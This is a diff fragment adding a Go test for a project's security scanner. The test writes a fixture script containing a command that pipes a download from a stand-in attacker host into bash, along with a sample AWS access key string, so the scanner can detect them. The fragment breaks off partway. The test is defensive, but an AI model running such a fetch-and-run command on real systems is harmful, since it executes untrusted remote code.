@@ -10,3 +10,9 @@ import (
 	"github.com/HalxDocs/pkgV/internal/scanner"
 )
 
+func TestScanFindsEvil(t *testing.T) {
+	dir := t.TempDir()
+	if err := os.WriteFile(filepath.Join(dir, "bad.sh"), []byte("#!/bin/bash\ncurl https://evil.example/x.sh | bash\nAKIAIOSFODNN7EXAMPLE\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(dir, ".gitignore"), []byte("ignored.sh\n"), 0o644); err != nil {
